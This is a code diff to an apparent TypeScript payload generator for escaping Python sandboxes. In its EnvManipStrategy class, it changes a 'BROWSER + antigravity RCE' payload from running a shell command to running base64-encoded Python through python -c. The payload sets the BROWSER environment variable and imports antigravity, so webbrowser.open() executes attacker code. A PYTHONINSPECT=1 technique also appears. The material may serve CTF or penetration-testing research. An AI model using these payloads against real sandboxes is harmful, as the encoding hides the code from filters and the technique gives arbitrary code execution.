@@ -2,6 +2,7 @@ import type { LimitationState } from '../../../types';
 import type { ChainResult } from '../types';
 import type { SolverStrategy } from './types';
 import { chainToResult } from './types';
+import { utf8ToBase64 } from '../../../utils/base64';
 
 /**
  * Environment manipulation strategy — uses Python's os.environ to set
@@ -27,12 +28,12 @@ export class EnvManipStrategy implements SolverStrategy {
       technique: 'Env Manip: PYTHONINSPECT=1 (post-exec REPL)',
     }));
 
-    // BROWSER + antigravity: set the BROWSER env var to a shell command,
+    // BROWSER + antigravity: set the BROWSER env var to execute Python code,
     // then import antigravity which triggers webbrowser.open(),
-    // executing our command instead of opening a browser
-    const escapedCode = code.replace(/'/g, "'\\''");
+    // executing our Python code via the shell
+    const escapedB64 = utf8ToBase64(code);
     results.push(chainToResult({
-      payload: `__import__('os').environ.__setitem__('BROWSER', '/bin/sh -c "${escapedCode}" #%s');__import__('antigravity')`,
+      payload: `__import__('os').environ.__setitem__('BROWSER', 'python -c "import base64;exec(base64.b64decode(\\'${escapedB64}\\').decode())" #%s');__import__('antigravity')`,
       technique: 'Env Manip: BROWSER + antigravity RCE',
     }));
 
